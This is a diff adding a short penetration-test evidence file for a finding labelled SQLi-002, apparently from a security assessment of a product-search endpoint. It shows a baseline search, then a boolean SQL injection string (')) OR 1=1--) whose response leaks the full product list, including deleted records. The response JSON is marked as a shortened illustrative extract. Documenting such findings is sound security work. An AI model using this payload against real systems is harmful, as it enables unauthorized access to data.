@@ -1,0 +1,75 @@
+# SQLi-002 — Response Evidence
+
+## 1. Baseline Search Response
+
+**Input:**
+```text
+q=test123
+```
+
+**HTTP Status:**
+```http
+HTTP/1.1 200 OK
+```
+
+**Response Body:**
+```json
+{
+  "status": "success",
+  "data": []
+}
+```
+
+**Observation:**
+
+The application returned an empty product list for a search term with no matching products.
+
+---
+
+## 2. Boolean SQL Injection Response
+
+**Test Input:**
+```text
+')) OR 1=1--
+```
+
+**HTTP Status:**
+```http
+HTTP/1.1 200 OK
+```
+
+**Response Body:**
+
+```json
+{
+  "status": "success",
+  "data": [
+    {
+      "id": 1,
+      "name": "Apple Juice (1000ml)",
+      "deletedAt": null
+    },
+    {
+      "id": 2,
+      "name": "Orange Juice (1000ml)",
+      "deletedAt": null
+    }
+  ]
+}
+```
+
+**Observation:**
+
+The response contained a broad product list instead of the empty result returned by the baseline search.
+
+The actual captured response contained additional product records, including records with non-null `deletedAt` values.
+
+*Note: The JSON above is a shortened illustrative extract, not the full original response.*
+
+---
+
+## 3. Conclusion
+
+The observed behavior is consistent with Boolean-based SQL injection in the product-search endpoint.
+
+The baseline request returned no results, while the crafted input returned a broad product list.
